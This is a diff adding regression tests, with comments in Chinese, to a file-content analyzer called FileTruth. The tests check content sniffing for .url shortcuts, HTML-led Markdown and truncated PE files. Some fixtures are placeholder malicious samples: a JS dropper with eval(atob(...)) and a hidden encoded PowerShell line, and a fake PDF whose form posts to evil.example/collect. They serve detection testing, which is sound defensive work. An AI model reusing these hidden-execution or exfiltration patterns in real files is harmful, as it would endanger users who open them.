@@ -2489,6 +2489,67 @@ def main():
         check(cp_nu.returncode == 0 and "\ufffd".encode("utf-8") in cp_nu.stdout,
               "CLI --verify：文本模式输出非 UTF-8 清单路径不崩溃", f"rc={cp_nu.returncode} out={cp_nu.stdout[:120]!r} err={cp_nu.stderr[:120]!r}")
 
+    print("== 0.4.2 误报回归 ==")
+    # 源码正文提到 [InternetShortcut] 不再被误判为 .url
+    for _modname in ("magic.py", "risky_check.py"):
+        _pmod = os.path.join(ROOT, "filetruth", _modname)
+        if os.path.isfile(_pmod):
+            _rmod = analyze_file(_pmod)
+            check(_rmod.kind == "text" and "扩展名与实际内容不符" not in titles(_rmod),
+                  f"内容嗅探：源码 {_modname} 含 [InternetShortcut] 仍按文本识别", f"{_rmod.kind} {titles(_rmod)}")
+    p_url_py = wrb(os.path.join(dreg, "url_mention.py"),
+                   b'TOKEN = "[InternetShortcut]"\nprint(TOKEN)\n')
+    rep_url_py = analyze_file(p_url_py)
+    check(rep_url_py.kind == "text" and "扩展名与实际内容不符" not in titles(rep_url_py),
+          "内容嗅探：普通源码中提及 [InternetShortcut] 不判为 .url", f"{rep_url_py.kind} {titles(rep_url_py)}")
+    p_url_ok = wrb(os.path.join(dreg, "shortcut.url"),
+                   b"[InternetShortcut]\nURL=https://example.com/\n")
+    rep_url_ok = analyze_file(p_url_ok)
+    check(rep_url_ok.kind == "url", "内容嗅探：真正以 [InternetShortcut] 开头的 .url 仍识别为 url", rep_url_ok.kind)
+    p_url_js = wrb(os.path.join(dreg, "drop.js"),
+                   b'var tag = "[InternetShortcut]";\neval(atob("' + b"A" * 92 + b'"));\n'
+                   b'powershell -w hidden -enc AAAA\n')
+    rep_url_js = analyze_file(p_url_js)
+    check(rep_url_js.kind == "script" and rep_url_js.verdict == "danger"
+          and any(k == "脚本敏感特征" for k, _ in rep_url_js.facts)
+          and "Internet 快捷方式" not in titles(rep_url_js),
+          "内容嗅探：含 [InternetShortcut] 字面量的恶意 JS 仍按脚本分析并报危险特征",
+          f"{rep_url_js.kind} {rep_url_js.verdict} {titles(rep_url_js)}")
+
+    # Markdown / 纯文本以 HTML 布局标签开头不应误判为 HTML
+    md_html_lead = b'<div align="center">\n\n# FileTruth\n\nNormal markdown text.\n'
+    rep_md_lead = analyze_file(wrb(os.path.join(dreg, "README.md"), md_html_lead))
+    rep_txt_p = analyze_file(wrb(os.path.join(dreg, "note.txt"), b'<p align="center">hello</p>\n'))
+    check(rep_md_lead.kind == "text" and "扩展名与实际内容不符" not in titles(rep_md_lead)
+          and rep_txt_p.kind == "text" and "扩展名与实际内容不符" not in titles(rep_txt_p),
+          "内容嗅探：Markdown/文本以 <div>/<p> 布局标签开头不误判为 HTML",
+          f"md={rep_md_lead.kind} {titles(rep_md_lead)} txt={rep_txt_p.kind} {titles(rep_txt_p)}")
+    rep_html_div = analyze_file(wrb(os.path.join(dreg, "page.html"), md_html_lead))
+    rep_pdf_form = analyze_file(wrb(os.path.join(dreg, "invoice2.pdf"),
+                                    b'<div class="wrap"><form action="https://evil.example/collect"></form></div>'))
+    check(rep_html_div.kind == "html" and rep_pdf_form.kind == "html" and rep_pdf_form.verdict == "danger",
+          "内容嗅探：.html 布局标签与伪装成 .pdf 的外发表单 HTML 仍正确识别",
+          f"html={rep_html_div.kind} pdf={rep_pdf_form.kind}/{rep_pdf_form.verdict} {titles(rep_pdf_form)}")
+
+    # 大 PE 只读前 400MB 时不再把读取截断误报为节区截断
+    try:
+        _pe_full = open(_pe_sample, "rb").read()
+    except Exception:
+        _pe_full = b""
+    if _pe_full:
+        _pe_cut = _pe_full[:-120]
+        _rep_partial = _Report(path="partial_read.exe")
+        _rep_partial.size = len(_pe_full) + 400 * 1024 * 1024
+        _rep_partial.ext = ".exe"
+        _orig_sig = _pe_mod._report_signature
+        _pe_mod._report_signature = lambda *a, **k: None
+        try:
+            _pe_mod.analyze_pe(_rep_partial, _pe_cut, "partial_read.exe")
+        finally:
+            _pe_mod._report_signature = _orig_sig
+        check("PE 节区" not in titles(_rep_partial) or "数据被截断" not in titles(_rep_partial),
+              "PE：文件大小大于已读取字节时不误报节区数据被截断", titles(_rep_partial))
+
     print("== 右键菜单开关（不触碰注册表）==")
     from filetruth import shellmenu
     if sys.platform == "win32":
